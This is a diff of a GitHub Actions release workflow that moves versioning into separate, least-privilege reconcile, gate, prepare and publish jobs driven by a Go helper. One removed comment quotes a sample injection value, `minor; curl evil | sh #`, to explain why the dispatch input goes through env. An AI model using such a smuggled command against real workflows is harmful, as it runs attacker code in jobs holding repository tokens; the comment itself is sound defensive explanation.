@@ -15,7 +15,7 @@ name: 🏷️ Version
 # job concluded success (a light run skips them, and a skipped leg proves
 # nothing). The heavy layer's own trigger (debounced push, schedule or
 # dispatch) does not matter here: the jobs say whether it ran.
-# Three more rules answer before anything is installed or pushed:
+# Three more rules answer before anything is installed or written:
 #   - at most one release a day: the newest v* tag younger than
 #     MIN_TAG_AGE_HOURS skips with a notice (the next heavy run past the mark
 #     releases);
@@ -29,20 +29,54 @@ name: 🏷️ Version
 # maintenance line — as it finds it, ignores the daily cap and the heavy-run
 # proof, and is the way to ship a fix that cannot wait. The automatic path
 # releases main only. scripts/ci/release-line-ref.sh validates the input
-# before any git command reads it. The major hold — the step before
-# release-it — is the one guard no run ignores: while main carries a breaking
-# change, an automatic run skips green with a notice and a non-major dispatch
-# from main is refused, and only the exact N+1.0.0 dispatch cuts; a release/vN
-# line never cuts a major. The decision lives in
+# before any git command reads it. The major hold — run by the gate on the
+# input, and by publish on release-it's recommendation — applies to every
+# run, automatic or dispatched: while main carries a breaking change (as
+# release-it's recommendation, handed over by the untrusted prepare job,
+# says), an automatic run skips green with a notice and a non-major
+# dispatch from main is refused, and only the exact N+1.0.0 dispatch cuts;
+# a release/vN line never cuts a major. The decision lives in
 # scripts/ci/release-major-hold.sh, exercised by
-# internal/ciguard/release_major_hold_test.go; this file only gathers the
+# internal/ciguard/release_major_hold_test.go; main's helper gathers the
 # facts. A release below an existing stable release (a line's, once the
 # higher major exists) is published as not the latest
 # (scripts/ci/release-line-latest.sh). Both guards run as main's copies,
-# taken before the run moves to the released branch, whatever that branch's
-# own tree carries; release.yml and _build-image.yml read main's predicate
-# for the tag too. internal/ciguard/release_test.go
-# pins the automatic rule, internal/ciguard/release_line_test.go the line.
+# whatever the released branch's own tree carries; release.yml and
+# _build-image.yml read main's predicate for the tag too.
+# internal/ciguard/release_test.go pins the jobs,
+# scripts/ci/releaseflow's tests the plan and the derivation.
+#
+# The release is written through the GitHub API under the job's own token
+# (ADR-187) by scripts/ci/releaseflow, built from main's tree, and the
+# release commit is DERIVED by it, never taken from the job that runs
+# release-it:
+#   - reconcile (contents + actions: write) runs main's helper only: it
+#     finishes every release a previous run left pending, before any guard
+#     can turn this run away;
+#   - gate (read-only) runs main's scripts and helper: the heavy-run proof,
+#     the daily cap, and the plan — the base commit (the branch's tip, the
+#     proven one on an automatic run), its release (its package.json
+#     version, carried by its tag), commits since it, and the input's shape
+#     judged by main's major hold;
+#   - prepare (read-only, untrusted by design) runs release-it, its plugins
+#     and hooks, pnpm and the build, and hands over the version release-it
+#     recommends, the one it wrote and the CHANGELOG.md it wrote;
+#   - publish (contents + actions: write) runs main's helper only: it cuts
+#     exactly the gate's base (a branch that moved since skips green), accepts
+#     release-it's version only within bounds — the patch or minor successor
+#     of the base's release, the dispatch's exact input, a major only as the
+#     exact N+1.0.0 dispatch main's major hold releases — takes from the
+#     handover the new section's text alone — refused unless the file is
+#     byte for byte what the changelog plugin writes with main's header —
+#     derives the tree (the version in package.json and Chart.yaml, the
+#     section, main's floors aligner, main's corpus re-pin), and writes the
+#     pending marker, the commit (GitHub signs it; it names this run) under
+#     a compare-and-swap on the base, the annotated tag, the Release, the
+#     dispatches of every workflow the tag's push and the commit's push used
+#     to start (a push of the job token starts none; trivy aside), then the
+#     done marker.
+# The writing jobs and the gate are pinned step for step by
+# internal/ciguard; no checkout persists a credential.
 on:
   workflow_dispatch:
     inputs:
@@ -62,14 +96,14 @@ on:
     types: [completed]
     branches: [main]
 
-# One release at a time, whatever the trigger, and none of them cancelled. Two
-# release-its must never run concurrently: when a push is rejected, release-it
-# rolls back by deleting the remote tag of the version it computed
-# (`git push origin --delete vX`) — and if the other run just pushed that same
-# version, that is the other run's tag, leaving a release commit on main with
-# no tag. A group also keeps only ONE pending run by default and cancels it
-# when a newer one queues, which would let the run following an ordinary Tests
-# completion silently replace a pending heavy-run release or dispatch.
+# One release at a time, whatever the trigger, and none of them cancelled.
+# The compare-and-swap refuses a release commit on a branch that moved, and
+# the markers refuse a second cut of a version, but the tag, the Release and
+# the dispatches are separate calls: two runs at once could race to write a
+# stage, or the second could judge the daily cap before the first's tag
+# exists. A group also keeps only ONE pending run by default and cancels it
+# when a newer one queues, which would let the run following an ordinary
+# Tests completion silently replace a pending heavy-run release or dispatch.
 # `queue: max` keeps up to 100 pending runs, in order; a run behind a release
 # finds the daily cap reached, or main's tip already released.
 concurrency:
@@ -77,14 +111,17 @@ concurrency:
   cancel-in-progress: false
   queue: max
 
-permissions:
-  contents: write
-  id-token: write
-  # The heavy-run proof reads the jobs of the Tests run that triggered this one.
-  actions: read
+# Nothing at the workflow level: each job says what it needs.
+permissions: {}
+
+env:
+  # The one shape of a release tag, vX.Y.Z — no prerelease, no leading
+  # zero — for the daily cap (awk ERE).
+  RELEASE_TAG: '^v(0|[1-9][0-9]*)\.(0|[1-9][0-9]*)\.(0|[1-9][0-9]*)$'
 
 jobs:
-  version:
+  # Finishes what a previous run left pending. Main's helper, nothing else.
+  reconcile:
     if: >-
       github.event_name == 'workflow_dispatch' ||
       (github.event_name == 'workflow_run' &&
@@ -93,44 +130,34 @@ jobs:
       github.event.workflow_run.head_repository.full_name == github.repository &&
       contains(fromJSON('["push", "schedule", "workflow_dispatch"]'), github.event.workflow_run.event))
     runs-on: ubuntu-latest
-    # Runs queue behind one another and none is ever cancelled, so a hung run
-    # would hold every release behind it for the 6-hour default. A release
-    # takes minutes.
-    timeout-minutes: 30
-    env:
-      # At most one automatic release a day. 20 h rather than 24: the heavy
-      # run drifts with the pushes that trigger it, and a release cut at 09:00
-      # must not push the next day's to the day after.
-      MIN_TAG_AGE_HOURS: "20"
+    timeout-minutes: 20
+    permissions:
+      # The tag, the Release and the markers of a pending release.
+      contents: write
+      # Its dispatches, and the runs it reads to skip the ones done.
+      actions: write
+    outputs:
+      branch: ${{ steps.line.outputs.branch }}
     steps:
-      - name: Get GitHub App Token
-        id: token
-        uses: SocialGouv/token-bureau@1ff14fd08c4972ea9c65a2b958c7ce41d4f28036 # main
-        with:
-          token-bureau-url: https://token-bureau.fabrique.social.gouv.fr
-          audience: socialgouv
-
       - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
         with:
-          # main's tip as this run finds it, whatever the trigger: the event's
-          # own commit can be behind the release a queued run ahead of it cut.
-          # Every run checks out main, whatever line it releases: the ref
-          # validation and the heavy-run proof below are scripts of main's
-          # tree, and the step that moves to the released branch comes after
-          # them.
           ref: main
           fetch-depth: 0
-          token: ${{ steps.token.outputs.token }}
+          persist-credentials: false
+
+      - uses: actions/setup-go@924ae3a1cded613372ab5595356fb5720e22ba16 # v6.5.0
+        with:
+          go-version-file: go.mod
+          # No restored build cache: another workflow could have written it.
+          cache: false
 
       - name: Pick the branch this run releases
         # main on an automatic run; on a dispatch, the `ref` input once it
         # is exactly main or release/vN — refused otherwise, before any git
         # command reads it. The input reaches the script through env, never
-        # through an expression in `run:`. While the checkout is still main,
-        # the step also copies the release guards (the major hold, the latest
-        # predicate) out of the tree: the tip step moves to the released
-        # branch, and a line's own copy of a guard is a file nobody reviewed
-        # on main — the major and latest steps run main's copies.
+        # through an expression in `run:`. The step also builds main's
+        # release helper and takes main's guards, which the reconciliation
+        # runs.
         id: line
         env:
           EVENT: ${{ github.event_name }}
@@ -141,6 +168,58 @@ jobs:
           bash scripts/ci/release-line-ref.sh >> "$GITHUB_OUTPUT"
           mkdir -p "${RUNNER_TEMP}/release-guards"
           cp scripts/ci/release-major-hold.sh scripts/ci/release-line-latest.sh "${RUNNER_TEMP}/release-guards/"
+          go build -mod=vendor -o "${RUNNER_TEMP}/release-guards/releaseflow" ./scripts/ci/releaseflow
+
+      - name: Finish a release a previous run left incomplete
+        # Before any guard that may turn this run away: every release a
+        # previous run left pending is finished here, from its pending marker
+        # alone, never from a commit message — and only once main's helper
+        # proved its commit is the derivation of an admissible version, signed
+        # by GitHub, carried by no pull request. A marker whose attempt landed
+        # on no release line is deleted; a done release is never touched.
+        id: reconcile
+        env:
+          GH_TOKEN: ${{ github.token }}
+        run: '"${RUNNER_TEMP}/release-guards/releaseflow" reconcile -latest-script "${RUNNER_TEMP}/release-guards/release-line-latest.sh" -hold-script "${RUNNER_TEMP}/release-guards/release-major-hold.sh"'
+
+  # Decides whether to cut, and what: main's scripts and helper, read-only.
+  gate:
+    needs: reconcile
+    runs-on: ubuntu-latest
+    timeout-minutes: 15
+    permissions:
+      contents: read
+      # The heavy-run proof reads the jobs of the Tests run that triggered
+      # this one.
+      actions: read
+    env:
+      # At most one automatic release a day. 20 h rather than 24: the heavy
+      # run drifts with the pushes that trigger it, and a release cut at 09:00
+      # must not push the next day's to the day after.
+      MIN_TAG_AGE_HOURS: "20"
+    outputs:
+      base: ${{ steps.plan.outputs.base }}
+      increment: ${{ steps.plan.outputs.increment }}
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          ref: main
+          fetch-depth: 0
+          persist-credentials: false
+
+      - uses: actions/setup-go@924ae3a1cded613372ab5595356fb5720e22ba16 # v6.5.0
+        with:
+          go-version-file: go.mod
+          # No restored build cache: another workflow could have written it.
+          cache: false
+
+      - name: Take main's release machinery
+        id: machinery
+        run: |
+          set -euo pipefail
+          mkdir -p "${RUNNER_TEMP}/release-guards"
+          cp scripts/ci/release-major-hold.sh scripts/ci/release-line-latest.sh "${RUNNER_TEMP}/release-guards/"
+          go build -mod=vendor -o "${RUNNER_TEMP}/release-guards/releaseflow" ./scripts/ci/releaseflow
 
       - name: Release only after a green heavy run
         # The job's condition admitted a Tests run of main that succeeded; this
@@ -178,7 +257,7 @@ jobs:
           esac
 
       - name: At most one automatic release a day
-        # The newest v* tag, by creation date, younger than MIN_TAG_AGE_HOURS
+        # The newest release tag, by creation date, younger than MIN_TAG_AGE_HOURS
         # skips the run with a notice: the next green heavy run past the mark
         # releases. A dispatch is an operator's explicit request and ignores
         # the cap.
@@ -196,7 +275,9 @@ jobs:
             echo "due=true" >> "$GITHUB_OUTPUT"
             exit 0
           fi
-          newest="$(git for-each-ref --sort=-creatordate --count=1 --format='%(refname:short) %(creatordate:unix)' 'refs/tags/v*')"
+          # Release tags only (vX.Y.Z): a stray `vscode-ext` or a
+          # releaseflow marker never counts as today's release.
+          newest="$(git for-each-ref --sort=-creatordate --format='%(refname:short) %(creatordate:unix)' 'refs/tags/v*' | awk '!found && $1 ~ /'"$RELEASE_TAG"'/ { print; found = 1 }')"
           if [ -z "$newest" ]; then
             echo "no v* tag yet — releasing"
             echo "due=true" >> "$GITHUB_OUTPUT"
@@ -204,7 +285,8 @@ jobs:
           fi
           tag="${newest% *}"
           created="${newest##* }"
-          age=$(( $(date -u +%s) - created ))
+          now="$(date -u +%s)"
+          age=$(( now - created ))
           if [ "$age" -lt $(( MIN_TAG_AGE_HOURS * 3600 )) ]; then
             echo "::notice::No release: ${tag} was cut $(( age / 3600 )) h ago, under the ${MIN_TAG_AGE_HOURS} h daily cap — the next green heavy run past the mark releases; a dispatch releases now."
             echo "due=false" >> "$GITHUB_OUTPUT"
@@ -213,160 +295,186 @@ jobs:
           echo "${tag} was cut $(( age / 3600 )) h ago — releasing"
           echo "due=true" >> "$GITHUB_OUTPUT"
 
-      - uses: actions/setup-go@924ae3a1cded613372ab5595356fb5720e22ba16 # v6.5.0
+      - name: Plan the cut
+        # The base is the released branch's tip, which an automatic run
+        # releases only when it is the commit the heavy run proved; its
+        # release is its package.json version, which its tag must carry. No
+        # commit since that release skips. Main's major hold judges the
+        # input's shape now, before anything is installed; it judges
+        # release-it's recommendation in publish. An empty base means
+        # nothing to cut; the increment is the input, its shape proven.
+        id: plan
         if: steps.daily.outputs.due == 'true'
+        env:
+          GH_TOKEN: ${{ github.token }}
+          BRANCH: ${{ needs.reconcile.outputs.branch }}
+          EVENT: ${{ github.event_name }}
+          INPUT: ${{ github.event.inputs.version }}
+          PROVEN: ${{ github.event.workflow_run.head_sha }}
+        run: |
+          set -euo pipefail
+          "${RUNNER_TEMP}/release-guards/releaseflow" plan -branch "$BRANCH" -event "$EVENT" -input "$INPUT" -proven "$PROVEN" -hold-script "${RUNNER_TEMP}/release-guards/release-major-hold.sh" >> "$GITHUB_OUTPUT"
+          printf 'increment=%s\n' "$INPUT" >> "$GITHUB_OUTPUT"
+
+  # Runs release-it, its plugins and hooks, pnpm and the build: untrusted by
+  # design. It reads only, has no token in any step's environment (the
+  # runner still hands every job its own ACTIONS_RUNTIME_TOKEN, for artifacts
+  # and the Actions cache), reads nothing of the
+  # event but what the gate proved, and hands over release-it's
+  # recommendation, the version it wrote and the CHANGELOG.md it wrote — the
+  # publish job judges the version within its bounds and reads the new
+  # section's text out of the file, nothing else.
+  prepare:
+    needs: gate
+    if: needs.gate.outputs.base != ''
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    permissions:
+      contents: read
+    outputs:
+      version: ${{ steps.collect.outputs.version }}
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          # The base the gate planned, with every tag: release-it reads the
+          # last release from them.
+          ref: ${{ needs.gate.outputs.base }}
+          fetch-depth: 0
+          persist-credentials: false
+
+      - uses: actions/setup-go@924ae3a1cded613372ab5595356fb5720e22ba16 # v6.5.0
         with:
           go-version-file: go.mod
+          # Nothing restored, nothing saved: no cache crosses this job.
+          cache: false
 
       - uses: actions/setup-node@48b55a011bda9f5d6aeb4c2d9c7362e8dae4041e # v6.4.0
-        if: steps.daily.outputs.due == 'true'
         with:
           node-version: "24"
 
       - name: Install deps
-        if: steps.daily.outputs.due == 'true'
         run: corepack enable && pnpm install --frozen-lockfile
 
-      - name: Configure git
-        if: steps.daily.outputs.due == 'true'
-        run: |
-          git config user.name "github-actions[bot]"
-          git config user.email "github-actions[bot]@users.noreply.github.com"
-
-      - name: Release the branch's tip only if the heavy run proved it
-        # The checkout above ran minutes ago, and runs wait in line behind one
-        # another: move to the released branch's current tip first — main,
-        # or the release/vN line a dispatch named — or release-it would
-        # commit onto a stale tree and its push fail. The branch is checked
-        # out under its own name, tracking origin, so release-it pushes its
-        # commit and tag there. An automatic run then releases only when
-        # main's tip IS the commit the heavy run proved — a commit merged
-        # since was never judged by the heavy layer, so the run skips with a
-        # notice and the next green heavy run releases. A dispatch releases
-        # the tip as it finds it. Dependencies are reinstalled only when the
-        # lockfile moved with the tip.
-        id: tip
-        if: steps.daily.outputs.due == 'true'
-        env:
-          EVENT: ${{ github.event_name }}
-          PROVEN_SHA: ${{ github.event.workflow_run.head_sha }}
-          BRANCH: ${{ steps.line.outputs.branch }}
+      - name: Ask release-it for its recommendation
+        # The version the conventional commits since the last release ask
+        # for, with no increment — empty when none bumps. Main's major hold
+        # reads it in publish.
+        id: recommend
         run: |
           set -euo pipefail
-          if [ -z "${BRANCH:-}" ]; then
-            echo "::error::no branch to release: the line step answered nothing"
-            exit 2
-          fi
-          before="$(git rev-parse HEAD)"
-          if ! git fetch --quiet origin "+refs/heads/${BRANCH}:refs/remotes/origin/${BRANCH}"; then
-            echo "::error::cannot fetch ${BRANCH} from origin — a release/vN line is created by an operator first (docs/agents/workflow/release-line.md)"
-            exit 1
-          fi
-          git checkout --quiet -B "$BRANCH" "origin/${BRANCH}"
-          tip="$(git rev-parse HEAD)"
-          if [ "$EVENT" = "workflow_run" ] && [ "$tip" != "$PROVEN_SHA" ]; then
-            echo "::notice::No release: ${BRANCH} is at ${tip}, not ${PROVEN_SHA}, the commit the heavy run proved — the next green heavy run releases; a dispatch releases now."
-            echo "release=false" >> "$GITHUB_OUTPUT"
-            exit 0
-          fi
-          if [ "$tip" != "$before" ]; then
-            echo "moved from ${before:0:9} (main at the checkout) to ${BRANCH} at ${tip:0:9}"
-            if ! git diff --quiet "$before" HEAD -- package.json pnpm-lock.yaml pnpm-workspace.yaml; then
-              pnpm install --frozen-lockfile
-            fi
-          fi
-          echo "release=true" >> "$GITHUB_OUTPUT"
+          recommended="$(pnpm --silent exec release-it --release-version --ci --no-git.requireUpstream)"
+          printf 'recommended=%s\n' "$recommended" >> "$GITHUB_OUTPUT"
 
-      - name: Skip the release when nothing changed since the last tag
-        # A queued run can find the tip already released by the run ahead
-        # of it, and a dispatch passes an explicit increment (`minor` by
-        # default), which would cut an empty release — so every run checks
-        # first.
-        id: changes
-        if: steps.tip.outputs.release == 'true'
+      - name: Write the release files with release-it
+        # The dispatch's increment, or none (the recommendation); files
+        # only — no commit, no tag, no push, no GitHub Release, whatever the
+        # tree's .release-it.mjs says. The checkout is the planned commit,
+        # detached: no upstream to require.
+        id: files
+        if: steps.recommend.outputs.recommended != '' || needs.gate.outputs.increment != ''
+        env:
+          INCREMENT: ${{ needs.gate.outputs.increment }}
+        run: pnpm release-it ${INCREMENT:+"$INCREMENT"} --ci --no-git.commit --no-git.tag --no-git.push --no-git.requireUpstream --no-github.release
+
+      - name: Hand the cut over to the publish job
+        id: collect
+        env:
+          RECOMMENDED: ${{ steps.recommend.outputs.recommended }}
+        run: go run -mod=vendor ./scripts/ci/releaseflow collect -out "${RUNNER_TEMP}/release-cut" -recommended "$RECOMMENDED" >> "$GITHUB_OUTPUT"
+
+      - uses: actions/upload-artifact@043fb46d1a93c77aae656e7c1c64a875d1fc6a0a # v7.0.1
+        with:
+          name: release-cut
+          path: ${{ runner.temp }}/release-cut
+          if-no-files-found: error
+          retention-days: 7
+
+  # Writes the release it derives itself. Main's helper, nothing else.
+  publish:
+    needs: [reconcile, gate, prepare]
+    if: needs.prepare.outputs.version != ''
+    runs-on: ubuntu-latest
+    timeout-minutes: 30
+    permissions:
+      # The markers, the commit, the tag and the Release.
+      contents: write
+      # The dispatches, and the runs it reads to skip the ones done.
+      actions: write
+    steps:
+      - uses: actions/checkout@3d3c42e5aac5ba805825da76410c181273ba90b1 # v7.0.1
+        with:
+          ref: main
+          fetch-depth: 0
+          persist-credentials: false
+
+      - uses: actions/setup-go@924ae3a1cded613372ab5595356fb5720e22ba16 # v6.5.0
+        with:
+          go-version-file: go.mod
+          # No restored build cache: another workflow could have written it.
+          cache: false
+
+      - name: Take main's release machinery
+        id: helper
         run: |
           set -euo pipefail
-          LAST_TAG="$(git describe --tags --abbrev=0 2>/dev/null || true)"
-          if [ -z "$LAST_TAG" ]; then
-            echo "has_changes=true" >> "$GITHUB_OUTPUT"
-            echo "no previous tag — releasing"
-          elif [ "$(git rev-list --count "${LAST_TAG}..HEAD")" -gt 0 ]; then
-            echo "has_changes=true" >> "$GITHUB_OUTPUT"
-            echo "commits since ${LAST_TAG} — releasing"
-          else
-            echo "has_changes=false" >> "$GITHUB_OUTPUT"
-            echo "::notice::no commit since ${LAST_TAG} — nothing to release"
-          fi
+          mkdir -p "${RUNNER_TEMP}/release-guards"
+          cp scripts/ci/release-major-hold.sh scripts/ci/release-line-latest.sh "${RUNNER_TEMP}/release-guards/"
+          go build -mod=vendor -o "${RUNNER_TEMP}/release-guards/releaseflow" ./scripts/ci/releaseflow
 
-      - name: Hold a major until an operator dispatches its exact version
-        # release-it cuts a major from a single `feat!:` commit, and an
-        # explicit dispatch increment overrides the bump its changelog
-        # recommends — so the first `!` after v7 would auto-cut v8 here, and a
-        # dispatched `minor` would ship the breaking changes under a 7.x
-        # minor. This release hold answers every run that may release, a
-        # dispatch included (unlike the daily cap and the heavy-run proof): an
-        # automatic run whose recommended version is the next major skips
-        # green with a notice and no tag; a dispatched patch, minor,
-        # same-major version or blank input from main is refused; only the
-        # exact 8.0.0-style dispatch cuts. On a release/vN line no major is
-        # ever cut: patch, minor or vN.x.y only, and a line carrying a
-        # breaking change is refused. The decision and its exit codes live in
-        # scripts/ci/release-major-hold.sh, exercised by
-        # internal/ciguard/release_major_hold_test.go — this step only
-        # gathers the facts from the tree release-it will release, runs
-        # main's copy of the script (taken by the line step), and a verdict
-        # other than release skips release-it below.
-        id: major
-        if: steps.changes.outputs.has_changes == 'true'
+      - uses: actions/download-artifact@3e5f45b2cfb9172054b4087a40e8e0b5a5461e7c # v8.0.1
+        with:
+          name: release-cut
+          path: ${{ runner.temp }}/release-cut
+
+      - name: Decide the release and record its intent
+        # The helper cuts exactly the gate's base — a branch that moved
+        # since skips green with a notice; accepts release-it's version
+        # within its bounds, main's major hold judging its recommendation;
+        # takes the section's text alone from the handover; derives the
+        # tree in a worktree of the base; and writes the intent — run,
+        # event, input, branch, base, version, recommendation, derived
+        # change — for the next step to record in this run.
+        id: intent
         env:
+          GH_TOKEN: ${{ github.token }}
+          BASE: ${{ needs.gate.outputs.base }}
+          BRANCH: ${{ needs.reconcile.outputs.branch }}
           EVENT: ${{ github.event_name }}
           INPUT: ${{ github.event.inputs.version }}
-        run: |
-          set -euo pipefail
-          REF="$(git rev-parse --abbrev-ref HEAD)"
-          CURRENT="$(git describe --tags --abbrev=0 --match 'v[0-9]*')"
-          CURRENT="${CURRENT#v}"
-          RECOMMENDED="$(pnpm release-it --release-version --ci)"
-          export REF CURRENT RECOMMENDED
-          bash "${RUNNER_TEMP}/release-guards/release-major-hold.sh" >> "$GITHUB_OUTPUT"
+          PROVEN: ${{ github.event.workflow_run.head_sha }}
+        run: '"${RUNNER_TEMP}/release-guards/releaseflow" intent -dir "${RUNNER_TEMP}/release-cut" -base "$BASE" -branch "$BRANCH" -event "$EVENT" -input "$INPUT" -proven "$PROVEN" -hold-script "${RUNNER_TEMP}/release-guards/release-major-hold.sh" -out "${RUNNER_TEMP}/release-intent/intent.json" >> "$GITHUB_OUTPUT"'
 
-      - name: Publish as the latest release only above every stable release
-        # A release below an existing stable release — a release/vN line's
-        # once a higher major exists — must not become GitHub's "Latest
-        # release": every reader of "latest" (the releases page,
-        # /releases/latest, install scripts) would go back to an older build.
-        # The decision is scripts/ci/release-line-latest.sh's, over
-        # the exact version release-it is about to cut and origin's tags, in
-        # main's copy taken by the line step; release-it below passes it as
-        # --github.makeLatest.
-        id: latest
-        if: steps.changes.outputs.has_changes == 'true' && steps.major.outputs.verdict == 'release'
-        env:
-          RELEASE_VERSION: ${{ github.event.inputs.version }}
-        run: |
-          set -euo pipefail
-          VERSION="$(pnpm release-it ${RELEASE_VERSION:+"$RELEASE_VERSION"} --release-version --ci)"
-          export VERSION
-          tags="$(git ls-remote --tags --refs origin 'v*')"
-          printf '%s\n' "$tags" | bash "${RUNNER_TEMP}/release-guards/release-line-latest.sh" >> "$GITHUB_OUTPUT"
+      # The intent, recorded in this run before anything is written: only a
+      # job of this run can add an artifact to it, and reconcile and
+      # verify-tag hold the release commit to it.
+      - uses: actions/upload-artifact@043fb46d1a93c77aae656e7c1c64a875d1fc6a0a # v7.0.1
+        if: steps.intent.outputs.cut == 'true'
+        with:
+          name: release-intent
+          path: ${{ runner.temp }}/release-intent/intent.json
+          if-no-files-found: error
+          retention-days: 90
 
-      - name: Run release-it
-        if: steps.changes.outputs.has_changes == 'true' && steps.major.outputs.verdict == 'release'
+      - name: Write the release through the API
+        # The helper decides again, requires the intent it recorded — in the
+        # file and as this run's release-intent artifact, byte for byte —
+        # and writes the pending marker, the commit (createCommitOnBranch,
+        # expectedHeadOid = the base, a Release-Run trailer naming this
+        # run), the tag, the Release (the section as its body, make_latest
+        # from main's predicate on every create and edit), the dispatches
+        # (at the tag: release.yml, release-images.yml, image.yml; on the
+        # branch with source_sha: docs.yml, image.yml; on the branch without
+        # it: 🧪 Tests and windows.yml when the release writes into their
+        # push filters — a heavy run, as every dispatch is), then the done
+        # marker on the tag object. Whatever stage fails, the release stays
+        # pending and the next run's reconcile finishes it.
+        id: publish
+        if: steps.intent.outputs.cut == 'true'
         env:
-          # Use the token-bureau App token so the GitHub Release that
-          # release-it creates carries an App identity. Releases created
-          # under the default GITHUB_TOKEN do not fan out `release:
-          # published` to other workflows (GitHub blocks the recursion),
-          # which would silently starve any workflow listening for it.
-          GITHUB_TOKEN: ${{ steps.token.outputs.token }}
-          # Pass the workflow_dispatch input through an env var, never inline
-          # GitHub-expression interpolation, so a dispatch value like
-          # `minor; curl evil | sh #` can't break out of the `run:` shell and
-          # execute arbitrary code in a job holding the App token + id-token:
-          # write (GHA script-injection). ${VAR:+"$VAR"} preserves the
-          # "empty input on an automatic run → no positional arg" behaviour.
-          RELEASE_VERSION: ${{ github.event.inputs.version }}
-          # true or false, never empty: an empty value would hand release-it
-          # an option without a value.
-          MAKE_LATEST: ${{ steps.latest.outputs.latest }}
-        run: pnpm release-it ${RELEASE_VERSION:+"$RELEASE_VERSION"} --ci --github.makeLatest="$MAKE_LATEST"
+          GH_TOKEN: ${{ github.token }}
+          BASE: ${{ needs.gate.outputs.base }}
+          BRANCH: ${{ needs.reconcile.outputs.branch }}
+          EVENT: ${{ github.event_name }}
+          INPUT: ${{ github.event.inputs.version }}
+          PROVEN: ${{ github.event.workflow_run.head_sha }}
+        run: '"${RUNNER_TEMP}/release-guards/releaseflow" publish -dir "${RUNNER_TEMP}/release-cut" -base "$BASE" -branch "$BRANCH" -event "$EVENT" -input "$INPUT" -proven "$PROVEN" -latest-script "${RUNNER_TEMP}/release-guards/release-line-latest.sh" -hold-script "${RUNNER_TEMP}/release-guards/release-major-hold.sh" -intent "${RUNNER_TEMP}/release-intent/intent.json"'
